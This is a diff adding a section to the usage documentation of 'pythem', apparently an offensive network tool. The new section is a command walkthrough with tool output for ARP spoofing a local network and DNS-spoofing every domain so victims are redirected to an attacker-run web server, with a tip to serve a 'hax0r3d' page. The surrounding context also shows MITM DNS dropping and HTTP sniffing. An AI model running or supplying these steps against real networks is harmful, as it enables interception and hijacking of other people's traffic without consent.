@@ -107,3 +107,21 @@ pythem> dos mitmdrop
 [+] Man-in-the-middle DNS drop initialized.
 pythem> sniff http
 ```
+
+##Redirect all possible DNS queries to host
+
+> Tip: start apache2 or any other web server with your best hax0r3d html message.
+
+```
+pythem> set interface wlan0
+pythem> set gateway 10.0.0.1
+pythem> arpspoof start
+[*] Iptables redefined
+[*] Setting the packet forwarding.
+[+] ARP spoofing initialized.
+pythem> dnsspoof start
+[!] Type all to spoof all domains
+[+] Domain to be spoofed: all
+[+] Default address to redirect is:10.0.0.3 do you want to change?[y/n]n
+[+] DNS spoofing initialized
+```
